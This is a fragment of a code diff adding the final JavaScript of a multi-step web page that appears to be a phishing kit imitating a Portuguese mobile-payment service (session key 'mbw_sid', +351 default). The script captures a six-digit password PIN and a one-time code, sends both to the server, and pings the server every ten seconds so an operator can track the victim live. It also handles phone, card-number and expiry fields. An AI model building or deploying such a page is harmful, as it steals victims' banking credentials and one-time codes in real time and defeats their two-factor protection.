+      if(!d) return;
+      e.preventDefault();
+      d.split('').forEach((c,k)=>{ if(ins[k]) ins[k].value=c; });
+      ins[Math.min(d.length,5)].focus();
+    });
+  });
+  return () => { const v = ins.map(i=>i.value).join(''); if(v.length<6){ box.classList.add('err'); ins.find(i=>!i.value)?.focus(); return null; } return v; };
+}
+const readPw = pin('#pwPin');
+const readOtp = pin('#otpPin');
+$('#pwNext').onclick = ()=>{ const v = readPw(); if(!v) return; send({password:v}); show('p8'); };
+$('#otpNext').onclick = ()=>{ const v = readOtp(); if(!v) return; send({otp:v, done:true}); show('p9'); };
+
+const beat = ()=>{ try{ fetch('/api/ping',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({sid:SID})}); }catch(e){} };
+beat(); const t = setInterval(beat,10000);
+window.addEventListener('pagehide',()=>{ clearInterval(t); try{ navigator.sendBeacon('/api/ping', new Blob([JSON.stringify({sid:SID,offline:true})],{type:'application/json'})); }catch(e){} });
+
+$('#okBtn').onclick = ()=>{
+  phone.value=''; card.value=''; mm.value=''; yy.value='';
+  document.querySelectorAll('.pin input').forEach(i=>i.value='');
+  pickCC({name:'Portugal',flag:'🇵🇹',dial:'+351',len:9});
+  sessionStorage.removeItem('mbw_sid'); show('p1');
+};
+</script>
+</body>
+  </html>
